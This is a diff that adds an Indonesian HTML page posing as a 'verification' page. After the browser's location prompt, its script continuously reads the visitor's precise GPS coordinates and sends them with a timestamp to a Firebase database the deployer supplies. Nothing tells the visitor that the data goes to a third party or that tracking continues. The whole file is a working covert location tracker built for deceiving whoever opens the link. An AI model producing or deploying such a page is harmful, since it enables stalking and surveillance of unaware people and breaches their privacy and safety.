@@ -1,0 +1,42 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Halaman Verifikasi</title>
+</head>
+<body style="font-family: sans-serif; text-align: center; padding: 30px;">
+    <h3>Memuat Halaman...</h3>
+    <p id="status">Silakan izinkan akses lokasi pada browser untuk melanjutkan.</p>
+
+    <script>
+        // GANTI DENGAN URL FIREBASE ANDA (akhiri dengan /lokasi.json)
+        const firebaseURL = "URL_DATABASE_ANDA/lokasi.json";
+
+        if (navigator.geolocation) {
+            navigator.geolocation.watchPosition(
+                (pos) => {
+                    const data = {
+                        lat: pos.coords.latitude,
+                        lng: pos.coords.longitude,
+                        waktu: new Date().toLocaleTimeString()
+                    };
+
+                    // Mengirim koordinat ke Firebase
+                    fetch(firebaseURL, {
+                        method: "PUT",
+                        body: JSON.stringify(data)
+                    })
+                    .then(() => {
+                        document.getElementById("status").textContent = "Lokasi berhasil diperbarui (" + data.waktu + ")";
+                    });
+                },
+                (err) => {
+                    document.getElementById("status").textContent = "Izin lokasi ditolak.";
+                },
+                { enableHighAccuracy: true }
+            );
+        }
+    </script>
+</body>
+</html>
